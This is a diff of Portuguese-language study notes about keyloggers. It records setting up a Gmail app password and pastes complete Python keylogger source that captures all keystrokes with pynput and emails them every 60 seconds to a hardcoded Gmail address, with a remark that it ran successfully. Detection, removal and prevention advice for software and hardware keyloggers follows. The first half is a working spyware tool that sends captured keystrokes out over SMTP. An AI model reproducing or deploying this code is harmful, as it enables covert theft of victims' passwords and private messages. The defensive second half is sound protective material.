@@ -256,5 +256,159 @@ acessado o site "https://myaccount.google.com/apppasswords"
 criado o app name na pagina "keylogger"
 Criado a senha do app no site google.
 No terminal do visual studeo code rodar o comando "source venv/bin/activate"
-No visual studeo code aberto novo arquivo com o nome "keylogger_email.py"
+No visual studeo code criado novo arquivo com o nome "keylogger_email.py"
+Colocado o codigo no arquivo "keylogger_email.py"
 
+
+"from pynput import keyboard
+import smtplib
+from email.mime.text import MIMEText
+from threading import Timer, Lock
+
+log = ""
+lock = Lock()
+
+EMAIL_ORIGEM = "demokeylogger2027@gmail.com"
+EMAIL_DESTINO = "demokeylogger2027@gmail.com"
+SENHA_EMAIL = "SENHA DO APP GOOGLE"
+
+def enviar_email():
+    global log
+    with lock:
+        texto = log
+        log = ""
+    if texto:
+        msg = MIMEText(texto, "plain", "utf-8")
+        msg["Subject"] = "Dados Capturados pelo keylogger"
+        msg["From"] = EMAIL_ORIGEM
+        msg["To"] = EMAIL_DESTINO
+        try:
+            server = smtplib.SMTP("smtp.gmail.com", 587, timeout=30)
+            server.starttls()
+            server.login(EMAIL_ORIGEM, SENHA_EMAIL)
+            server.send_message(msg)
+            server.quit()
+        except Exception as e:
+            print("Erro ao enviar:", e)
+    Timer(60, enviar_email).start()
+
+def on_press(key):
+    global log
+    with lock:
+        try:
+            if key.char is not None:
+                log += key.char
+        except AttributeError:
+            if key == keyboard.Key.space:
+                log += " "
+            elif key == keyboard.Key.enter:
+                log += "\n"
+            elif key == keyboard.Key.backspace:
+                log += "[<]"
+
+with keyboard.Listener(on_press=on_press) as listener:
+    enviar_email()
+    listener.join()
+rodado o codigo no terminal "python keylogger_email.py" 
+nao teve nenhum erro o arquivo rodou normal  funcionou
+
+
+I. Detecção: Como determinar se há um keylogger
+Sinais de keylogger de software
+
+Keyloggers bem escritos quase não deixam vestígios; os keyloggers de baixa qualidade podem apresentar os seguintes sintomas:
+
+Atraso óbvio ao digitar, caracteres que não aparecem
+
+Lentidão do sistema, especialmente ao digitar
+
+Conexões de saída anormais (keyloggers precisam enviar dados de volta)
+
+Contas comprometidas sem motivo (sinal mais claro)
+
+Processos desconhecidos no Gerenciador de Tarefas, extensões de navegador não instaladas por você
+
+Métodos de detecção manuais
+
+Área de verificação	Método de operação	Pontos de atenção
+Processos	Ctrl+Shift+Esc para abrir o Gerenciador de Tarefas	Focar em nomes aleatórios de processos ou processos que consomem recursos quando você não está usando o computador
+Itens de inicialização	Aba "Inicialização" do Gerenciador de Tarefas	Desativar entradas desconhecidas
+Extensões de navegador	Revisar extensões instaladas em cada navegador	Keyloggers frequentemente se disfarçam como ferramentas de produtividade ou bloqueadores de anúncios
+Tarefas agendadas	Abrir o Agendador de Tarefas	O malware pode criar tarefas agendadas para se reinstalar
+Detecção por ferramentas
+
+O Windows Defender tem capacidade de detecção baseada em comportamento e nuvem, mas não consegue detectar 100% dos keyloggers novos ou altamente personalizados (especialmente ataques sem arquivos ou abuso de ferramentas legítimas). Para melhorar a taxa de detecção, pode:
+
+Ativar o Isolamento do Núcleo (Integridade de Memória)
+
+Ativar todas as opções em "Proteção contra exploits"
+
+Executar regularmente verificação completa: Start-MpScan -ScanType FullScan no PowerShell
+
+Ferramentas auxiliares recomendadas:
+
+Process Explorer (ferramenta oficial da Microsoft): verificar se há processos suspeitos escutando eventos de teclado
+
+GlassWire: monitorar tráfego de saída anormal
+
+Malwarebytes: ferramenta de verificação de segunda opinião, múltiplas fontes da Microsoft recomendam
+
+Detecção de keylogger de hardware
+
+Keyloggers de hardware são dispositivos físicos inseridos entre o teclado e o computador, ou teclados modificados. É necessário inspecionar fisicamente:
+
+Verificar a interface USB entre o teclado e o computador, procurando adaptadores extras
+
+Verificar se o teclado em si apresenta anomalias (peso, aparência)
+
+Em laptops, verificar se há dispositivos desconhecidos nas portas USB
+
+II. Mitigação: O que fazer após detectar
+Etapas de remoção de keylogger de software
+
+Desconectar da rede imediatamente: evitar que dados continuem vazando
+
+Entrar no Modo de Segurança: impedir que a maioria dos malwares seja carregada
+
+Executar verificação antivírus: usar o software de segurança principal + pelo menos uma ferramenta de verificação secundária (como Malwarebytes)
+
+Verificar programas instalados: desinstalar aplicativos desconhecidos recentemente instalados
+
+Limpar extensões e dados do navegador: remover extensões desconhecidas, limpar cookies e cache
+
+Verificar tarefas agendadas: excluir entradas desconhecidas
+
+Casos graves: fazer backup de arquivos importantes e reinstalar o sistema operacional
+
+Ferramentas de verificação recomendadas pela Microsoft incluem: TDSSKiller (para rootkits), Malwarebytes, Microsoft Malicious Software Removal Tool (MRT), Microsoft Safety Scanner.
+
+Ações essenciais após limpeza
+
+Após remover o keylogger, deve alterar imediatamente todas as senhas de serviços acessados a partir deste computador, incluindo e-mail, banco, redes sociais, etc.. Porque as credenciais podem já ter sido roubadas.
+
+III. Proteção: Como prevenir a infecção
+Camada de software
+
+Manter sistema e aplicativos atualizados: patches de segurança são a primeira linha de defesa
+
+Ativar proteção em tempo real: Windows Defender ou outro software antimalware confiável
+
+Não abrir anexos de e-mail desconhecidos: especialmente os inesperados, mesmo que pareçam vir de conhecidos
+
+Não instalar software pirateado: keyloggers frequentemente são distribuídos junto com software pirateado
+
+Usar teclado virtual ao inserir senhas: se suspeitar de infecção, use o teclado virtual na tela para inserir senhas
+
+Ativar filtro SmartScreen do navegador e bloqueador de pop-ups
+
+Camada de hardware
+
+Inspecionar fisicamente regularmente: verificar a interface do teclado e portas USB, procurando dispositivos extras
+
+Não usar cabos USB ou teclados desconhecidos: dispositivos como O.MG Cable podem registrar e injetar teclas secretamente
+
+Em ambientes de alta segurança: considerar soluções de criptografia de teclado (como criptografia HID baseada em Diffie-Hellman), mas atualmente estão em fase de pesquisa e ainda não são produtos comerciais populares
+
+Camada de conscientização
+
+Keyloggers são frequentemente instalados através de engenharia social (phishing, anexos maliciosos) ou acesso físico (alguém que você conhece instala secretamente). Manter bons hábitos de senha e controle de acesso físico ao dispositivo são igualmente importantes.
